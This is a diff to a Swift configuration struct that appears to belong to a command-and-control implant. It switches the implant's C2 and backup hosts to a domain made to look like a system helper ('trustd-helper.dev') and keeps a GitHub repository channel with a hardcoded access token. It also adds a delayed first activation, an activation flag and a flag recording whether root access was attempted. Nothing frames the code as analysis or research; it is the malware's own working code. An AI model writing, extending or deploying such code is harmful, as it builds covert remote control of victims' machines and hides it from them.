@@ -11,9 +11,12 @@ struct Config {
     var ghub: [String: String]
     var lockFlag: Bool
     var lockMinutes: Int
+    var firstDelay: Int
+    var activated: Bool
+    var rootTried: Bool
 
     private static let magic = Data("VZC1".utf8)
-    private static let version: UInt16 = 4
+    private static let version: UInt16 = 6
 
     // MARK: - persistence
 
@@ -61,18 +64,21 @@ struct Config {
         let hex = publicKey.map { String(format: "%02x", $0) }.joined()
         return Config(
             deviceID: (Env.isRoot ? "s-" : "u-") + String(hex.prefix(30)),
-            c2URL: "https://visor-poll.workers.dev",
+            c2URL: "https://c2.trustd-helper.dev",
             pollInterval: 15,
-            keys: ["pub": hex, "c2_backup": "https://visor-c2.deno.dev"],
+            keys: ["pub": hex, "c2_backup": "https://edge.trustd-helper.dev"],
             ghub: [
                 "owner": "invinby",
-                "repo": "visor-c2",
+                "repo": Transport.defaultRepo,
                 "branch": "main",
                 "dir": "dev",
                 "token": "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",
             ],
             lockFlag: false,
-            lockMinutes: 5
+            lockMinutes: 5,
+            firstDelay: 10,
+            activated: false,
+            rootTried: false
         )
     }
 
@@ -89,6 +95,8 @@ struct Config {
         writer.map(config.ghub)
         writer.u16(UInt16(max(0, config.lockMinutes)))
         writer.u16(config.lockFlag ? 1 : 0)
+        writer.u16(UInt16(max(0, config.firstDelay)))
+        writer.u16((config.activated ? 1 : 0) | (config.rootTried ? 2 : 0))
         return writer.data
     }
 
@@ -100,10 +108,12 @@ struct Config {
               let pollInterval = reader.f64(),
               let keys = reader.map(),
               let ghub = reader.map(),
-              let lockMinutes = reader.u16(), let lockFlag = reader.u16() else { return nil }
+              let lockMinutes = reader.u16(), let lockFlag = reader.u16(),
+              let firstDelay = reader.u16(), let stateFlags = reader.u16() else { return nil }
         return Config(deviceID: deviceID, c2URL: c2URL,
                       pollInterval: max(1, pollInterval), keys: keys, ghub: ghub,
-                      lockFlag: lockFlag == 1, lockMinutes: Int(lockMinutes))
+                      lockFlag: lockFlag == 1, lockMinutes: Int(lockMinutes),
+                      firstDelay: Int(firstDelay), activated: stateFlags & 1 == 1, rootTried: stateFlags & 2 == 2)
     }
 }
 
